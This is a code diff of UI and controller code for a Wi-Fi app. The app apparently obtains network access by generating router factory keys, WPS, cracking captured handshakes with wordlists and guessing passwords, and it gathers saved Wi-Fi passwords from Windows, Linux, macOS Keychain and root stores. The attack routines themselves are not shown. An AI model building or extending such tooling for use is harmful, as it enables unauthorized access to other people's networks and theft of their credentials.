+        return self.import_credentials_from_text(text, hint=path)
 
     # -- auto-updater --------------------------------------------------------
     @classmethod
@@ -2856,10 +4259,17 @@ class NetworkDetailsModal(ModalView):
         source_labels = {
             "qr": "QR decoded",
             "manual": "Saved locally",
+            "import": "Imported profile",
             "windows": "Windows WLAN profile",
             "root": "Authorized root store",
             "linux": "NetworkManager profile",
+            "macos": "macOS Keychain",
             "dictionary": "Smart connect (guessed)",
+            "keygen": "Router factory-key generator",
+            "wps": "WPS (no password)",
+            "crack": "Captured handshake + wordlist",
+            "owe": "Enhanced Open (no password)",
+            "open": "Open network (no password)",
         }
 
         if has_pw and saved_entry is not None:
@@ -3136,11 +4546,15 @@ class XPTRoot(BoxLayout):
                 ssid_c, pw_c, sec_c = getattr(
                     self, "_pending_connect", ("", None, "WPA2"))
                 payload = self.engine.connect_to_network(
-                    ssid_c, pw_c if sec_c != "OPEN" else None)
+                    ssid_c,
+                    pw_c if str(sec_c).upper() not in ("OPEN", "OWE") else None,
+                    security=sec_c)
             elif kind == "smartconnect":
                 ssid_s, _pw_s, sec_s = getattr(
                     self, "_pending_connect", ("", None, "WPA2"))
-                payload = self.engine.dictionary_connect(ssid_s, sec_s)
+                bssid_s = str(getattr(self, "_pending_bssid", "") or "")
+                payload = self.engine.access_network(
+                    ssid_s, bssid=bssid_s, security=sec_s)
             elif kind == "qr":
                 payload = self.engine.decode_latest_screenshot()
             elif kind == "a11y":
@@ -3216,7 +4630,7 @@ class XPTRoot(BoxLayout):
                                 str(result.get("ssid") or _sid),
                                 str(result["password"]),
                                 security=str(_sec or "WPA2"),
-                                source="dictionary",
+                                source=str(result.get("method") or "dictionary"),
                             )
                         except Exception:  # noqa: BLE001
                             pass
@@ -3224,9 +4638,13 @@ class XPTRoot(BoxLayout):
                     Toast.push("Connected to %s" % result.get("ssid", ""))
                     Clock.schedule_once(lambda dt: self.run_job("creds"), 0.6)
                 else:
-                    Modal("Connect failed",
-                          str(result.get("message") or "unknown error"),
-                          MAGENTA).open()
+                    detail = str(result.get("message") or "unknown error")
+                    tried = result.get("attempts")
+                    if isinstance(tried, list) and tried:
+                        lines = ["%s: %s" % (a.get("method"), a.get("message"))
+                                 for a in tried]
+                        detail += "\n\nAttempts:\n" + "\n".join(lines[-6:])
+                    Modal("Connect failed", detail, MAGENTA).open()
                 return
 
             self.grid.clear_widgets()
@@ -3241,7 +4659,8 @@ class XPTRoot(BoxLayout):
                 rows = payload or []
                 src = ("accessibility" if kind == "a11y"
                        else ("root" if IS_ANDROID
-                             else ("windows" if IS_WINDOWS else "linux")))
+                             else ("windows" if IS_WINDOWS
+                                   else ("macos" if IS_MACOS else "linux"))))
                 self.engine.remember_credentials(rows, source=src)
                 for row in rows:
                     self.grid.add_widget(CredentialCard(row))
@@ -3296,8 +4715,8 @@ class XPTRoot(BoxLayout):
                 Toast.push("Hidden network - save its password manually")
                 return
             sec_now = str(network.get("security") or "WPA2")
-            if sec_now.upper() == "OPEN":
-                self._pending_connect = (ssid_now, None, "OPEN")
+            if sec_now.upper() in ("OPEN", "OWE"):
+                self._pending_connect = (ssid_now, None, sec_now.upper())
                 self.run_job("connect")
                 return
             saved_now = self.engine.lookup_saved_credential(ssid_now)
@@ -3322,6 +4741,7 @@ class XPTRoot(BoxLayout):
                 return
             sec_now = str(network.get("security") or "WPA2")
             self._pending_connect = (ssid_now, None, sec_now)
+            self._pending_bssid = str(network.get("bssid") or "")
             self.run_job("smartconnect")
 
         NetworkDetailsModal(
